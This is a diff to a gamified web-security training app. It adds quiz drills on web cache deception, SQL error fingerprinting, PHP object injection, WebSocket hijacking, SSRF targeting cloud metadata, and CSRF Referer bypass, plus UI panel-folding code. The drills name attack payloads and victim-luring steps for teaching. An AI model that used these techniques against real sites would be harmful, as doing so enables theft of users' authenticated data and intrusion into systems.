+     {type:"mc", q:"Mould 1 — /profile returns your data, but /profile/x.css 404s (the origin doesn't ignore the suffix). What delimiter trick might still work?",
+      o:["/profile;x.css or /profile%2fx.css — a delimiter the two parse differently","Just append ?x.css — a query string that the cache is sure to ignore anyway","Use /profile#x.css — a fragment the origin server never even sees","Rename the request /x.css/profile so the extension leads the path"], a:0, ok:"When a suffix won't attach, use delimiters (; %2f %00) the cache and origin disagree on."},
+     {type:"mc", q:"Mould 2 — /profile%00x.css: the origin serves your data, the cache stores it as .css. Why cache an AUTHENTICATED page at all?",
+      o:["Its static-extension rule overrides the don't-cache-authed rule","Because %00 automatically strips the Set-Cookie response header","Because .css is explicitly listed as public inside robots.txt","Because the trailing query string makes the whole response unkeyed"], a:0, ok:"Extension-based caching: the '.css' rule wins and stores the dynamic, authenticated body."},
+     {type:"mc", q:"Mould 3 — to get the VICTIM's data, not yours, what has to happen?",
+      o:["Lure the logged-in victim to open your URL, then fetch the cached copy","Just request the crafted URL yourself while logged out of the app entirely","Wait for the cache entry to expire and then request it exactly once","Brute-force sequential profile IDs until one of them returns data"], a:0, ok:"The victim's authed response must be the one cached under the static key — lure them first, then read it."}],
+   hint:"a delimiter the cache/origin disagree on → their authed body cached as static → lure the victim, then fetch the cached copy.",
+   ex:"Web cache deception: when a plain suffix won't attach, use a delimiter (; %2f %00) the cache and origin parse differently so the origin serves dynamic data while the cache stores it as static .css. Lure the victim so THEIR response is cached, then fetch it. (Distinct from cache POISONING.)"},
+
+ // ==== batch 3 (2026-12-15) : WS2 weakest-class chests — reasoning-first, mc length-balanced ===
+ rdsrv:{type:"sort", q:"Each error fragment is an engine talking. Sort by WHO's really speaking — read the first words.",
+   bins:["MySQL / MariaDB","Microsoft SQL Server","PostgreSQL","Oracle"],
+   items:[
+     {t:"…check the manual that corresponds to your MySQL server version", b:0},
+     {t:"Msg 102: Incorrect syntax near ')'", b:1},
+     {t:"Unclosed quotation mark after the character string", b:1},
+     {t:"ERROR: syntax error at or near \"'\"", b:2},
+     {t:"invalid input syntax for integer: \"abc\"", b:2},
+     {t:"ORA-00933: SQL command not properly ended", b:3}],
+   hint:"Read the first word. ORA- / Msg / ERROR: are name tags — and MySQL literally signs its errors.",
+   ex:"Signatures: MySQL = 'check the manual…MySQL server version'; MSSQL = 'Incorrect syntax near' / 'Unclosed quotation mark' (and Msg N); Postgres = 'ERROR: … at or near' and 'invalid input syntax for …'; Oracle = ORA-#####. Name the dialect first — it picks your comment style, concat operator and version() call."},
+ deser:{type:"steps", q:"Deserialization — three moulds, from recognition to the byte count that bites.",
+   steps:[
+     {type:"mc", q:"Mould 1 — a cookie base64-decodes to a value beginning  O:4:\"User\":2:{  . What is it, and why does it matter?",
+      o:["Serialized PHP object → unserialize() auto-runs magic methods on it",
+         "A JWT payload → decode the header to read its alg claim",
+         "A gzip stream → inflate it to see the session fields",
+         "A random CSRF token → unique per session, so nothing to exploit here"], a:0,
+      ok:"O:4:\"…\" is PHP's serialize() signature (rO0 would be Java). unserialize() auto-runs magic methods on your object."},
+     {type:"mc", q:"Mould 2 — the field is  s:6:\"wiener\"  and you want the value  admin  instead. Which edit actually parses?",
+      o:["s:5:\"admin\" — fix N to the new byte length",
+         "s:6:\"admin\" — keep N, you only changed the value",
+         "s:5:\"wiener\" — shrink N and leave the value as-is",
+         "s:13:\"admin\" — pad N so the parser never under-reads"], a:0,
+      ok:"s:5:\"admin\" — s:N: is a BYTE count, so change the string AND set N to match (admin = 5)."},
+     {type:"order", q:"Mould 3 — order a PHP object-injection attack from recognition to exploit.",
+      items:["Spot a serialized object reaching unserialize() (an O: prefix in a cookie/param)",
+             "Find a magic method (__wakeup / __destruct) that fires on deserialization",
+             "Craft an object whose properties steer that method toward a dangerous sink",
+             "Fix every s:N: byte count, then deliver the re-serialized blob"],
+      ok:"Recognise the sink, find the magic method, steer it with your object's fields, fix the counts, deliver."}],
+   hint:"O: prefix = PHP serialized object → magic methods run on YOUR data → the s:N: count must match the new byte length or it silently fails.",
+   ex:"Object injection: confirm attacker data hits unserialize(), find a magic method that auto-runs, set the object's properties so that method reaches a sink (file write, SQL, exec), then fix every s:N: byte count or unserialize() fails with NO error. Keep the original blob in a scratch tab — no reset button. phpggc supplies a gadget chain when the app's own classes won't."},
+ wsock:{type:"steps", q:"WebSockets — same old bugs, new transport. Three moulds.",
+   steps:[
+     {type:"mc", q:"Mould 1 — a chat app sends  {\"message\":\"hi\"}  over a WebSocket and your text renders to other users. What class is this, really?",
+      o:["Same injection bugs (XSS / SQLi) — the socket is just the transport",
+         "A WebSocket-only flaw with its own unique payloads",
+         "CSRF, because the socket rides the session cookie",
+         "Clickjacking — the invisible frame is what hosts the live socket connection"], a:0,
+      ok:"Strip the transport: {\"message\":\"<script>…\"} is the same reflected/stored input as any HTTP field."},
+     {type:"mc", q:"Mould 2 — the WS handshake authenticates with ONLY a session cookie, no CSRF token and no Origin check. What does that enable?",
+      o:["Cross-site WebSocket hijacking — your page opens an authed socket",
+         "Nothing — WebSockets can't be opened cross-origin at all",
+         "A desync, because cookies confuse the handshake framing",
+         "Session fixation — the session cookie is set well before the socket ever opens"], a:0,
+      ok:"No Origin/CSRF check + cookie auth = CSWSH: your page opens the socket with the victim's cookie."},
+     {type:"line", q:"Mould 3 — click the request that OPENS a WebSocket (the upgrade handshake).",
+      code:["GET /chat HTTP/1.1   ·   Accept: text/html",
+            "GET /chat HTTP/1.1   ·   Upgrade: websocket; Connection: Upgrade; Sec-WebSocket-Key: …",
+            "POST /chat HTTP/1.1   ·   Content-Type: application/json",
+            "GET /chat HTTP/1.1   ·   Accept: text/event-stream  (SSE)"], a:1,
+      ok:"Upgrade: websocket + Connection: Upgrade + Sec-WebSocket-Key → server replies 101 Switching Protocols."}],
+   hint:"Transport is a pipe: test the message CONTENT with your usual payloads. For CSWSH, ask who ELSE can open the socket with the victim's cookie.",
+   ex:"WebSocket messages carry the same classes as HTTP (XSS, SQLi) — test the content in Burp's WS history/repeater. No Origin/CSRF check on a cookie-authed handshake = CSWSH: your page opens the victim's authed socket and exfiltrates replies. The handshake is the GET with Upgrade: websocket + Sec-WebSocket-Key (101 reply); text/event-stream is one-way SSE, not WS."},
+ ssrfr:{type:"steps", q:"SSRF recon — before you bypass any filter, find WHERE the server fetches. Three moulds.",
+   steps:[
+     {type:"sort", q:"Mould 1 — which inputs are likely a server-side fetch sink?",
+      bins:["Likely a fetch sink","Not a fetch sink"],
+      items:[
+        {t:"stockApi=http://stock.internal/check?id=1 — a full URL parameter", b:0},
+        {t:"a Referer the server mirrors into a server-side request", b:0},
+        {t:"webhook_url you register and the server calls back", b:0},
+        {t:"sort=price — an enum the database uses", b:1},
+        {t:"csrf_token in a hidden form field", b:1}],
+      ok:"Full-URL params, webhooks/callbacks and mirrored headers are sinks; enums and tokens aren't."},
+     {type:"mc", q:"Mould 2 — no obvious URL param, but a 'Check stock' button makes the page load slower AND your Collaborator gets a hit. What's happening?",
+      o:["A server-side fetch is firing — a backend sink you can retarget",
+         "Just a slow browser — the Collaborator ping is unrelated background noise",
+         "It's blind XSS — your payload ran in an admin's browser",
+         "The cache is cold — the delay is only a first-time miss here"], a:0,
+      ok:"A Collaborator hit you didn't cause in the browser = the SERVER made the request. That's your sink."},
+     {type:"mc", q:"Mould 3 — Collaborator shows the server fetched a URL, and it matches your Referer header. What now?",
+      o:["Referer IS the sink — aim it at an internal host / 169.254.169.254",
+         "Nothing — Referer is browser-set and can't be changed on the wire",
+         "Remove the Referer so the request fails closed and errors out",
+         "Escalate to CRLF injection — a Referer sink always means header splitting"], a:0,
+      ok:"When the outbound request mirrors a header you control, that header IS the SSRF parameter."}],
+   hint:"A Collaborator hit you didn't cause from the browser means the SERVER fetched something. Find that sink — URL param, webhook, or a mirrored header — before any blocklist bypass.",
+   ex:"SSRF is about the sink, not the payload: full-URL params, webhooks/callbacks, and headers the server re-requests (Referer, X-Forwarded-Host for 'preview' features) are fetch sinks — confirm via a Collaborator pingback + timing change. Once you've found it, aim it at an internal service or the cloud metadata IP (169.254.169.254). You CAN edit Referer in Burp; it's not browser-locked."},
+ csrfr:{type:"steps", q:"CSRF — read the defense that's actually present, beat it, then deliver. Three moulds.",
+   steps:[
+     {type:"mc", q:"Mould 1 — a state-change POST has NO CSRF token, but the server rejects it unless the Referer matches its own domain. What beats THIS defense?",
+      o:["Suppress or spoof the Referer so the weak check passes",
+         "Steal the page's CSRF token with an XHR before posting it",
+         "Flip SameSite to None in the victim's cookie jar first",
+         "Replay the exact request from your own logged-in session"], a:0,
+      ok:"No token here — the only guard is a Referer check, so defeat THAT: suppress/spoof the Referer."},
+     {type:"mc", q:"Mould 2 — cookies are SameSite=Lax and the action requires POST. Why does a classic auto-submitting cross-site POST form FAIL here?",
+      o:["Lax drops cookies on cross-site POST; only top-level GET navigations carry them",
+         "The form's enctype is wrong, so the body never reaches the server",
+         "Lax blocks all cookies cross-site, GET and POST alike, no exceptions",
+         "POST triggers a CORS preflight request, and that preflight quietly strips the session cookie"], a:0,
+      ok:"Lax sends cookies only on top-level safe-method navigations — not a cross-site POST."},
+     {type:"order", q:"Mould 3 — your CSRF PoC works. Put the exploit-server delivery in the order that actually fires.",
+      items:["Paste the PoC HTML into the exploit server's body and set the Content-Type",
+             "Click STORE so the server saves your page at its URL",
+             "Click VIEW EXPLOIT to self-test the stored URL first",
+             "Click DELIVER TO VICTIM and confirm their state changed"],
+      ok:"Edit → STORE → (self-test) → DELIVER. Delivering before storing ships a stale/empty page."}],
+   hint:"Which guard is present — a token, a Referer check, or SameSite? Beat THAT one. Then: edit, STORE, self-test, deliver — in that order.",
+   ex:"Read the defense before the bypass. A Referer check (no token) falls to Referer suppression (<meta name=referrer content=no-referrer>); a token guard needs the token; SameSite=Lax only sends cookies on top-level GET navigations, so re-drive as a top-level GET if the endpoint allows it. Then the exploit-server procedure: edit → STORE → VIEW (self-test) → DELIVER. Skipping STORE is the classic 'payload was right but nothing happened' wall."},
 };
 /* renders one side-quest drill into a host div; reuses buildPuzzle + the door-puzzle look.
    The drill IS the side quest — solving it clears it. No lab, no homework. */
-function renderSidePuzzle(id, host, replay){
+function renderSidePuzzle(id, host, replay, onSolve){
   const p = SIDEPUZ[id]; if(!p || !host) return;
   const sq = SIDE.find(q=>q.id===id), solved = side.has(id); let misses = 0;
   host.innerHTML = `<div class="plbl">🧩 ${sq&&sq.g==="scroll"?"SCROLL RIDDLE":"CHEST DRILL"} ${solved?'<span class="star">⭐ cracked</span>':""}</div><div class="pq"></div><div class="pbody"></div><div class="pfb"></div>
@@ -1804,7 +2012,7 @@ function renderSidePuzzle(id, host, replay){
   const body = host.querySelector(".pbody"), fb = host.querySelector(".pfb");
   const finishUi = ()=>{ body.querySelectorAll("button,input").forEach(b=>b.disabled=true); const h=host.querySelector(".pHint"), g=host.querySelector(".pGive"); if(h) h.remove(); if(g) g.remove(); };
   const win = ()=>{ fb.innerHTML = `<div class="good">✔ ${esc(pick(PUZ_LINES.ok))}</div><div class="pex"></div>`; fb.querySelector(".pex").textContent = p.ex;
-    if(!side.has(id)){ side.add(id); LS.set("wop_side",[...side]); SFX.done(); toast("🧩 Drill cracked: "+esc(sq?sq.t:id)); if(side.size>=5) award("chest5"); renderSide(); } finishUi(); };
+    if(!side.has(id)){ side.add(id); LS.set("wop_side",[...side]); SFX.done(); toast("🧩 Drill cracked: "+esc(sq?sq.t:id)); if(side.size>=5) award("chest5"); renderSide(); } if(onSolve) onSolve(); finishUi(); };
   const lose = ()=>{ misses++; SFX.lock(); fb.innerHTML = `<div class="bad">✖ ${esc(misses>=3 && host.querySelector(".pHint") ? pick(PUZ_LINES.streak) : pick(PUZ_LINES.no))}</div>`; };
   if(solved && !replay){ fb.innerHTML = `<div class="pex"></div>`; fb.querySelector(".pex").textContent = p.ex; finishUi(); return; }
   buildPuzzle(p, body, win, lose);
@@ -1915,6 +2123,23 @@ function renderDungeons(){
       if(d.goals && s.size===d.goals.length){ const aid="dng"+d.n; if(ACH.find(a=>a.id===aid)) award(aid); }
       renderDungeons() });
   }
+  setDngCount();
+  if(LS.get("wop_fold_dng",null)===null){ const p=$("dngPanel"); if(p) p.classList.toggle("folded", dungeonsDone()); }
+}
+function dngCleared(d){
+  if(d.forge || UNL < d.day) return false;
+  if(d.goals) return (dfound[d.n]||[]).length >= d.goals.length;
+  if(d.map)   return drev.has(d.n) && (dfound[d.n]||[]).length >= DKEY1.length;
+  return false;
+}
+function dngStats(){ let open=0,done=0; for(const d of DUNGEONS){ if(d.forge||UNL<d.day) continue; open++; if(dngCleared(d)) done++; } return {open,done,total:DUNGEONS.length}; }
+function dungeonsDone(){ const s=dngStats(); return s.open>0 && s.done===s.open; }
+function setDngCount(){
+  const c=$("dngCount"); if(!c) return; const s=dngStats();
+  if(s.open===0){ c.textContent="· 🔒 opens in December"; return; }
+  let t="· "+(dungeonsDone()?"✔ ":"")+s.done+" / "+s.open+" cleared";
+  if(s.total>s.open) t+=" · more forging";
+  c.textContent=t;
 }
 /* ============================================================
    VIGNETTES — a little animated scene per door (2–24).
@@ -2284,6 +2509,12 @@ let phraseSolved=LS.get("wop_phrase",false);
 function letterShown(k){ return phraseSolved || DAYS.some(d=>done.has(d.d)&&LETTER_POS[d.d-1]===k) }
 function renderBoard(){
   const ph=$("phrase"), cards=$("cards"); if(!ph||!cards) return;
+  const ec=$("evCount");
+  if(ec){ const nd=DAYS.filter(d=>done.has(d.d)).length, all=nd===DAYS.length;
+    ec.textContent = phraseSolved
+      ? (all ? "· ✔ CASE CLOSED · "+nd+"/"+DAYS.length+" clues"
+             : "· ✔ phrase solved · "+nd+"/"+DAYS.length+" clues")
+      : "· "+nd+"/"+DAYS.length+" clues"; }
   let k=0, html="";
   for(const ch of PHRASE){ if(ch===" "){ html+='<span class="gap"></span>'; continue } const on=letterShown(k++); html+=`<span class="lt${on?" on":""}">${on?ch:"?"}</span>` }
   ph.innerHTML=html;
@@ -2304,7 +2535,9 @@ function wireBoard(){
   inp.addEventListener("keydown",e=>e.stopPropagation());
   f.onsubmit=e=>{ e.preventDefault(); const v=norm(inp.value).replace(/[^a-z]/g,"");
     if(v===PHRASE_LETTERS.toLowerCase()){ const early=![...PHRASE_LETTERS].every((_,i)=>letterShown(i)); phraseSolved=true; LS.set("wop_phrase",true);
-      if(early) award("detective"); SFX.secret(); toast(`🔍 <b>${PHRASE}.</b><br>Pip: "...oh. Oh no. That's the saddest sentence in the realm. We have to fix this."`,6500); renderBoard() }
+      if(early) award("detective"); SFX.secret(); toast(`🔍 <b>${PHRASE}.</b><br>Pip: "...oh. Oh no. That's the saddest sentence in the realm. We have to fix this."`,6500);
+      if(LS.get("wop_fold_ev",null)===null){ const p=$("evPanel"); if(p) p.classList.add("folded"); }
+      renderBoard() }
     else { SFX.lock(); toast(pick(["🔍 Pip: \"Not it. The board doesn't lie, but it does mumble.\"","🔍 Pip: \"Nope. Guess again, detective.\"","🔍 Pip: \"Close? Maybe? I can't tell, I'm a packet.\""])) } };
 }
 
@@ -2386,6 +2619,15 @@ function wireCracker(d){
   const box=$("dlg").querySelector("#crk"); if(!box) return; const btn=box.querySelector("button");
   btn.onclick=()=>{ box.classList.add("snap"); SFX.pop(); crackers++; LS.set("wop_crackers",crackers); if(crackers>=10) award("cracker");
     setTimeout(()=>{ box.innerHTML=`<span class="crown">👑</span><b>Pip's cracker joke</b> ${pick(["(≧◡≦)","♡","(＾▽＾)","✧"])}: `; box.appendChild(document.createTextNode(d.j)) },330) };
+}
+function popCracker(box, jokeText, prefixHTML, lockLabel){
+  if(!box) return; const btn=box.querySelector("button"); if(!btn||box.dataset.popped) return;
+  if(lockLabel){ btn.disabled=true; btn.onclick=null; btn.textContent=lockLabel; return; }
+  btn.disabled=false; btn.textContent="🎄 PULL PIP'S CRACKER";
+  btn.onclick=()=>{ if(box.dataset.popped) return; box.dataset.popped="1"; box.classList.add("snap"); SFX.pop();
+    crackers++; LS.set("wop_crackers",crackers); if(crackers>=10) award("cracker");
+    setTimeout(()=>{ box.innerHTML = prefixHTML || `<span class="crown">👑</span><b>Pip's cracker joke</b> ${pick(["(≧◡≦)","♡","(＾▽＾)","✧"])}: `;
+      box.appendChild(document.createTextNode(jokeText)); },330); };
 }
 function itemGet(d){
   const o=$("itemGet"); o.querySelector(".igi").replaceChildren(iconCanvas(d.i.ic,d.i.col,32));
@@ -2875,7 +3117,15 @@ setInterval(()=>{ if(performance.now()-lastAct>75000 && $("title").classList.con
 })();
 /* --- boot --- */
 placeHero(true); pipPos.x=hero.x-9; pipPos.y=hero.y+2; sel=currentQuest().d;
+function wireFold(panelId,key,defFolded){
+  const p=$(panelId); if(!p) return;
+  const h=p.querySelector("h2.fold"); if(!h) return;
+  let folded=LS.get(key,null); if(folded===null) folded=defFolded;
+  p.classList.toggle("folded",!!folded);
+  h.onclick=()=>{ const now=!p.classList.contains("folded"); p.classList.toggle("folded",now); LS.set(key,now); };
+}
 renderHud(); renderInv(); renderAch(); renderSide(); renderDungeons(); renderBoard(); wireBoard();
+wireFold("sidePanel","wop_fold_sq",true); wireFold("evPanel","wop_fold_ev",phraseSolved); wireFold("dngPanel","wop_fold_dng",dungeonsDone());
 requestAnimationFrame(frame);
 if(ymd(EFF)>ymd(REAL)) setTimeout(()=>toast("⏰ Pip: \"Hang on. Your clock says it's later than it is.<br>Is someone… editing localStorage?\""),1500);
 </script>
